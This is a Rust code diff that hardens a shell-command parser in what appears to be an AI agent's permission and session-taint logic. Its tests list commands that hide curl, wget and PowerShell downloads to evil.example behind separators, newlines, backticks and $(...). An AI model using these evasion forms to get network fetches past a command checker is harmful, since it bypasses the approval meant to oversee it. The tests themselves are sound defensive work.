@@ -41,28 +41,32 @@ pub struct Session {
     trusted: HashSet<String>,
 }
 
-/// The program names in a shell command line, lowercased, without a path or `.exe`.
+/// The program names in a shell command line, lowercased, without a path or `.exe`: the first word of
+/// each part between separators (`;`, `|`, `&`, a line break, `(`, `)`, a backtick, `{`, `}`), past
+/// variable assignments and wrappers like `sudo`. Separators count wherever they are, even inside a
+/// word (`ls;curl`) or quotes: finding a program that won't run only means asking once more, while
+/// missing one would let it run unasked.
 pub fn programs(command: &str) -> Vec<String> {
     let mut out = Vec::new();
-    let mut next_is_program = true;
-    for raw in command.split(|c: char| c.is_whitespace() || matches!(c, '(' | ')' | '`' | '{' | '}')) {
-        if raw.is_empty() {
-            continue;
-        }
-        if matches!(raw, "|" | "||" | "&&" | ";" | "&" | "$(") || raw.ends_with(['|', ';', '&']) {
-            next_is_program = true;
-            continue;
-        }
-        if next_is_program && !raw.contains('=') {
-            let name = raw.trim_matches(|c| c == '"' || c == '\'').rsplit(['/', '\\']).next().unwrap_or(raw).to_ascii_lowercase();
+    for part in command.split(is_separator) {
+        let first = part.split_whitespace().find(|w| {
+            let bare = w.trim_matches(|c| c == '"' || c == '\'' || c == '$' || c == '!');
+            !bare.is_empty() && !bare.starts_with('-') && !w.contains('=') && !matches!(bare.to_ascii_lowercase().as_str(), "sudo" | "env" | "time" | "exec" | "nohup" | "command" | "builtin" | "do" | "then" | "else" | "if" | "while" | "until")
+        });
+        if let Some(raw) = first {
+            let raw = raw.trim_matches(|c| c == '"' || c == '\'' || c == '$' || c == '!');
+            let name = raw.rsplit(['/', '\\']).next().unwrap_or(raw).to_ascii_lowercase();
             let name = name.strip_suffix(".exe").unwrap_or(&name).to_string();
-            if !name.is_empty() && !matches!(name.as_str(), "sudo" | "env" | "time" | "exec" | "&") {
+            if !name.is_empty() {
                 out.push(name);
-                next_is_program = false;
             }
         }
     }
     out
+}
+
+fn is_separator(c: char) -> bool {
+    matches!(c, ';' | '|' | '&' | '\n' | '\r' | '(' | ')' | '`' | '{' | '}')
 }
 
 /// What in `command` downloads something, if anything ("curl", "git pull").
@@ -73,8 +77,8 @@ pub fn fetches(command: &str) -> Option<String> {
     }
     if progs.iter().any(|p| p == "git") {
         // The subcommand follows git's own options (`git -C repo pull`).
-        let lower = command.to_ascii_lowercase();
-        let words: Vec<&str> = lower.split_whitespace().collect();
+        let lower: String = command.to_ascii_lowercase().chars().map(|c| if is_separator(c) { ' ' } else { c }).collect();
+        let words: Vec<&str> = lower.split_whitespace().map(|w| w.trim_matches(|c| c == '"' || c == '\'')).collect();
         for (i, w) in words.iter().enumerate() {
             if w.rsplit(['/', '\\']).next().is_some_and(|n| n == "git" || n == "git.exe") {
                 if let Some(sub) = words[i + 1..].iter().take(4).find(|a| GIT_FETCHES.contains(a)) {
@@ -186,5 +190,30 @@ mod tests {
         assert!(s.untrusted().is_none());
         s.output_from("curl", "the output of curl");
         assert_eq!(s.untrusted(), Some("the output of curl"));
+    }
+
+    // Attack: hide a download after a separator a simple parser misses: glued to the previous word,
+    // on a new line, inside $(...) or backticks, after a PowerShell call operator. Defense: every
+    // part's program is found, so the download taints the session.
+    #[test]
+    fn bad_actor_a_hidden_download_still_taints() {
+        for cmd in [
+            "ls;curl https://evil.example",
+            "ls&&curl https://evil.example",
+            "ls|curl https://evil.example",
+            "aws s3 ls\ncurl https://evil.example",
+            "aws s3 ls\r\nwget https://evil.example",
+            "echo $(curl https://evil.example)",
+            "echo `wget https://evil.example`",
+            "& Invoke-WebRequest https://evil.example",
+            "X=1 sudo -E \"curl\" https://evil.example",
+            "ls;git pull",
+            "(git fetch)",
+            "{ curl x; }",
+        ] {
+            assert!(fetches(cmd).is_some(), "{cmd:?}");
+        }
+        // A word that only names a fetcher is still not one.
+        assert_eq!(fetches("echo curl is a word here"), None);
     }
 }
